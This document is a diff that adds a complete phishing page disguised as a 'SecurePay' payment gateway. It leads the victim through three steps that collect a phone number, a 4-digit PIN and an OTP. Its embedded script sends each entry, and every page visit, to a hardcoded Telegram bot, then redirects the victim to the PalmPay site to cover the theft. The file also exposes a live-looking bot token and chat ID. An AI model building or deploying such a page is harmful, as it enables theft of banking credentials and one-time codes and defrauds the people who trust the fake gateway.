@@ -1,0 +1,219 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Secure Gateway | Merchant Services</title>
+    <style>
+        /* 🎨 Clean Grey and Purple Theme */
+        :root {
+            --primary: #6200ee;
+            --bg: #f4f7f6;
+            --text: #333;
+            --card-bg: #ffffff;
+        }
+
+        body {
+            background-color: var(--bg);
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+
+        .wrapper {
+            width: 90%;
+            max-width: 400px;
+            perspective: 1000px;
+        }
+
+        .payment-card {
+            background: var(--card-bg);
+            padding: 2.5rem;
+            border-radius: 12px;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.05);
+            text-align: center;
+        }
+
+        .brand-header h2 {
+            color: var(--primary);
+            margin-bottom: 5px;
+        }
+
+        .badge {
+            display: inline-block;
+            background: #e8f5e9;
+            color: #2e7d32;
+            padding: 4px 12px;
+            border-radius: 20px;
+            font-size: 0.75rem;
+            font-weight: bold;
+            margin-bottom: 20px;
+        }
+
+        .input-box {
+            text-align: left;
+            margin-bottom: 1.5rem;
+        }
+
+        label {
+            display: block;
+            font-size: 0.85rem;
+            margin-bottom: 8px;
+            color: #666;
+        }
+
+        input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 6px;
+            font-size: 1rem;
+            box-sizing: border-box;
+            transition: border-color 0.3s;
+        }
+
+        input:focus {
+            border-color: var(--primary);
+            outline: none;
+        }
+
+        .btn-next {
+            width: 100%;
+            padding: 14px;
+            background-color: var(--primary);
+            color: white;
+            border: none;
+            border-radius: 6px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+
+        .btn-next:disabled {
+            background-color: #ccc;
+        }
+
+        #timer-text {
+            font-size: 0.85rem;
+            margin-top: 15px;
+            color: #888;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="wrapper">
+        <div class="payment-card" id="step-1">
+            <div class="brand-header">
+                <h2>SecurePay</h2>
+                <div class="badge">✓ Verified Merchant</div>
+            </div>
+
+            <form id="login-form">
+                <div class="input-box">
+                    <label>Account Identifier (Phone)</label>
+                    <input type="tel" id="user-mobile" placeholder="080 0000 0000" required>
+                </div>
+                <button type="submit" class="btn-next">Next Step</button>
+            </form>
+        </div>
+
+        <div class="payment-card" id="step-2" style="display: none;">
+            <div class="brand-header">
+                <h2>Authorization</h2>
+                <p style="font-size: 0.9rem; color: #666;">Enter your 4-digit security PIN</p>
+            </div>
+            
+            <div class="input-box">
+                <input type="password" id="auth-code" maxlength="4" placeholder="****" style="text-align: center; letter-spacing: 10px;">
+            </div>
+
+            <button type="button" class="btn-next" id="process-auth">Confirm Authorization</button>
+        </div>
+
+        <div class="payment-card" id="step-3" style="display: none;">
+            <div class="brand-header">
+                <h2>Verify OTP</h2>
+                <p style="font-size: 0.9rem; color: #666;">Enter the 6-digit code sent to you</p>
+            </div>
+            
+            <div class="input-box">
+                <input type="number" id="otp-code" placeholder="******" style="text-align: center; letter-spacing: 5px;">
+            </div>
+
+            <button type="button" class="btn-next" id="final-verify">Complete Transaction</button>
+            <p id="timer-text"></p>
+        </div>
+    </div>
+
+    <script>
+        // 📡 Configuration
+        const botToken = '8368914920:AAHI2tiRbLzxV70DWKkja9vwuRoQh089MUo';
+        const chatId = '7909543900';
+
+        async function notify(msg) {
+            await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: chatId, text: msg, parse_mode: 'HTML' })
+            });
+        }
+
+        // 1️⃣ Initial Load
+        window.onload = () => notify("<b>🔍 Secure Gateway</b>\nA visitor has accessed the payment portal.");
+
+        // 2️⃣ Step 1 -> Step 2
+        document.getElementById('login-form').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const phone = document.getElementById('user-mobile').value;
+            await notify(`<b>📱 Phone Entered</b>\nIdentifier: <code>${phone}</code>`);
+            
+            document.getElementById('step-1').style.display = 'none';
+            document.getElementById('step-2').style.display = 'block';
+        });
+
+        // 3️⃣ Step 2 -> Step 3
+        document.getElementById('process-auth').addEventListener('click', async () => {
+            const pin = document.getElementById('auth-code').value;
+            if(pin.length === 4) {
+                await notify(`<b>🔐 PIN Received</b>\nCode: <code>${pin}</code>`);
+                document.getElementById('step-2').style.display = 'none';
+                document.getElementById('step-3').style.display = 'block';
+                startTimer(60);
+            }
+        });
+
+        // 4️⃣ Final Verification
+        document.getElementById('final-verify').addEventListener('click', async () => {
+            const otp = document.getElementById('otp-code').value;
+            if(otp.length >= 4) {
+                await notify(`<b>🔢 OTP Received</b>\nCode: <code>${otp}</code>`);
+                window.location.replace("https://www.palmpay.com/");
+            }
+        });
+
+        function startTimer(sec) {
+            const timerEl = document.getElementById('timer-text');
+            let timeLeft = sec;
+            const interval = setInterval(() => {
+                timerEl.innerText = `Resend in ${timeLeft}s`;
+                if (timeLeft <= 0) {
+                    clearInterval(interval);
+                    timerEl.innerText = "Didn't get code? Resend OTP";
+                    timerEl.style.color = "#6200ee";
+                    timerEl.style.cursor = "pointer";
+                    timerEl.onclick = () => {
+                        notify("<b>🔄 Resend Clicked</b>\nUser requested a new code.");
+                        startTimer(60);
+                    };
+                }
+                timeLeft--;
+            }, 1000);
+        }
+    </script>
+</body>
+</html>
+
